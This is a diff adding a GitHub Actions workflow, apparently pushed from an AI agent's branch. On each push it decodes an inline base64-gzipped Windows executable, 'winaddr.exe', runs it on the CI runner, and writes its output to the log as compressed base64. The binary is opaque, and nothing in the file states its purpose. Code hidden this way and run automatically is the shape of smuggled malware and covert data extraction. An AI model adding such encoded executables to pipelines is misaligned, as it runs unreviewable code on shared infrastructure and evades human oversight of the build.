@@ -1,0 +1,50 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: winaddr
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > winaddr.exe
+          H4sIAFVWMGsC/+1YfXATxxVfybJrjGyrYCee4hDZXIOnxere6SSdDTTyJ85UYIFsqxRDkK0zEsiSczrZ0KHEICvjs3DSzrT5aEsgZaaTtP2jgQ6DgSb2QHGZ
+          1v2wJzTAP4UwnXMclzShbsCA+lYnGUfYOH+1nWl25mn3vf3t7+2+fbt3p/Xf2o1UCCEN+nSxooXLbpCcx0/loF8tGik6qbKNFDV4vEF9hxDYIbja9a0uvz8g
+          6lt4vRDy671+fXW9Q98ecPMGCiF7DUI2lQZ9eVnf4STfX5FatViVg1AWKBkJoy4hyVmRtvp+d7JGdtXMItKQNRIH6hIEuvtUyXKmCKGShy3OqkJ7gfII4ArR
+          Zy+aYoT0D+k3iPxuEeruRYkJZT0YfBi/3SC4XaILoZfUiiGOyXlgj6wGBYYKMmCyeJ6lIDRoEHhfoBXF10TWRmKIljyAq0Sfl/+r0uhwNoU/yNz5z1i+rtiK
+          jiJsRZ7SIiuK5eeBLg1HH9NC7bmutyJ7bEw67zkNLWds7KiGIH+eUDKJklGkKFqiLEkoOqLkkR81pFzsIj3ZL1IaydDYuDOtcafKQ86C54CeONSAo8YmTyyG
+          YARD/OUXgKnMkBt5F2B0jL4SZQ8hwNKTAz3AL33U6HTK1yGbw+e0NeG7aSG5Kjz9SOgSHVtHT50mKT7QCvBTPySTaXLIAwp0lnHnow75aMLqLUpaHQ75ecV4
+          mpy7ge8VzSIRE3BipEeJpUWxvJ1OsP33sU1yXQLbM9toVIw7vxLLz4T1wboG6ancE4fJmsPTK0R7eDorZKenIoPik29mn74Xi8VeyzNXoLWxNIRCS3ptVJp8
+          EC6+PmjEO3p785gKZD1K2n3RI+CmKjQqewECzJMThfRkzcSjkcnQ0u7pbDGHngxPLxLTw9P6UI50ft3qvZRG2D/+KriJDIaeimYTlv234r4WyxSQKKb+ClXc
+          wfn9xJlDmUyWnAaA+CT661RSHHi+mwD0kam4WVyeRF5KTyATAGW+yd7T6ak8vS8TGD1FD1rHzRADJVVLpL9Em6nqqI+yRkVqjSRSmZKP0krNlI4elKqpPJAC
+          kEIQPQg1XE1pyKUnaSn5UNJJ0mtN+jyzl27JHanggvnA9GjlAMkT6cMxGTYtpzI8pAnfzgzdOJVJrP+Q30ylGtHMTbVqhkqek2pcbkulOrAg1btzUl2Sl6Un
+          93Zmu02aubd7VdJb3jzesGcUeiCh4aT3Q8T7bVSmfaMzJlLaWD65EKTzx/Vvp6RylvybtASdstmJFD78LKTwutDlBeO6Oe6T3ERriXtxvTT8Kfq2tLlnWzTD
+          /MmczLdkQhCZggzTiPWRqZMrYUJvtcOtkVv9Yd/ynitKjHJ7LsAdUzsTvX+pU6PX+wpx17e8tueKNBS6OP4jNaF9TRm8AZRhDUWuYTih0o3j+l+TACUn/4Z6
+          rtgcIrdUTehyNENZwF3ptnR2bCJy5YFFDMnlaSm50qSeJ4OjtRqF7v15ySbVKWSL5ifLXIjsSCrZGdW8ZNqFyBypZIH5yXQLkWWkkhXPS7YhT7apUtA30Tzo
+          8D4dEil4gtUW5J7QFpwiDyf5FfIkmP5SV0bV6m064XrKYXwdzX0Yt0Y7CyNT4pKolgrf+kL/HpW0hso9cOZuLHY8+63ZGbQDzZVBr5IHRG3oslwH3XBANfDo
+          hxM0wUq/TRm/8uHjScTC50q2Pb1l69km+6yrfSarB+u6T+YTQ79VFbpJT0lXmzbaPQQSM5E3jVh+IXnJMJGh4XOabWcdTZELymOjSfpDchpHkrdGSkyLyUkU
+          6fvnrwuADz1/ExnHSyc0sM7iJHf1A9zKWrdtORsZ3bedPHOki9IfFYj2B3cAXgsnbmTs/fC1XOnP3UPO3ne6R3D4dlbuiXdyT1zKrbycpB6/l6CeHb0N0nh4
+          6E74nqprIB633/+Xyx240z4BUcGe3oX6myBBaN+Aeg/IZmiT23gtSAnIepBmsHNQ14H8juBBHof2RagroW4A6erqQqK4RwyKCL47XD5PAFr6XXyHiDyi2BFE
+          u3ihhRcCQVRV3uz0+t2BrmCzY09Q5NuNTLNb8HbyQrCZF1ubg7zQ6W3lg/BWVuHgRZsrKNYIQkAg+rrZut/VzhMwL6D2YGlXi1ia0MhA0SWIoQ4yrVLiH/lB
+          xDb4CfrbO9AOXnS5wam/LYDaBJ6fUQIdvL+zw4/0/pDPh7qCzNNGxuCGZrvL60NBr38XeiYUEPm4cxQMhIRWHj0TEN0z64NJtCL9FmSrr6qw1dU7GpDT6Syt
+          a2iwI/1atEtoMSEaG2gDYzCi8nIabYGfreUcjTiMsrPi7+jJb2Rdyrv79aL77b5i5dtzrkKBnQGxgmwCaQERQPYVf7Z+hKoE3iXytV4fD2cZ1ez2inYhAHsS
+          BA32gCgVEDLFQCwO0V3n8rt9PNFtAZfb5m0RXMIeMhxtgvgSLtJ2Cl6FmATMz/sS4f28/KcKJBX5SFmMdTgfL8MrcAlmcDl+Eq/DNtyAN2MXbsPP4YP4ZXwY
+          H8MD+Cr+G57C01hLf5F+gv4qvZreRDvpHbSPfpY+SL9OD9HD9Ag9Ri9lnmAMDMvUMvVMI7OV6WA6me8wzzMvMYeYjxmNMdu41Kg30sZyo9W4y7jXGDFGjSeM
+          w8Y/GS8a1Ww++xi7gjWxX2erWTvLs0G2h+1jv8u+yJ5jR9n32A/Yj9iVplWmMpPDtMXkMnWajph+avqF6Zjpmulj0x2T2vw1s9X8lLnevNfcb37R/GPzBfNl
+          83vmcfMjlpUWbDFbqi2Nlm0Wt+UFy08sP7P80nLNIlv+brlpyeCKuRLOwLHcN7iNXAsnct/murnnuO9zb3DHuJPcGHeFu8qll+WU5ZWVlG0vayvzlSn/0bAk
+          nliDM7EWopmHC3Ah1mMKIroKY8xiDq/BVlyN6yCydojt/8L2/xuEtjDMABQAAA==
+          B64
+          set +e
+          timeout 60 ./winaddr.exe < /dev/null > winaddr.txt
+          echo "exit=$?"
+          sha256sum winaddr.txt
+          echo BEGIN-winaddr
+          gzip -9c winaddr.txt | base64 -w 4000
+          echo END-winaddr
